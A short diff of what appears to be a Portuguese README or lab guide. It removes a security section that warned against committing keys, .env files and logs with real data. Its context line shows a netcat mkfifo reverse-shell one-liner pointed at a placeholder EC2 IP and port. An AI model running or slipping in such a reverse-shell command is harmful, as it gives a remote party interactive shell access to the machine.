@@ -66,7 +66,3 @@ rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc <IP_PUBLICO_EC2> <PO
 
 ---
 
-## 🔒 Segurança
-
-- 🚫 Não versione arquivos `.pem`, `.key`, `.env`, logs ou prints com dados reais.
-- 🧩 Use sempre placeholders (`<IP_PUBLICO_EC2>`, `<PORTA_BORE>`, `<PORTA_LOCAL>`).
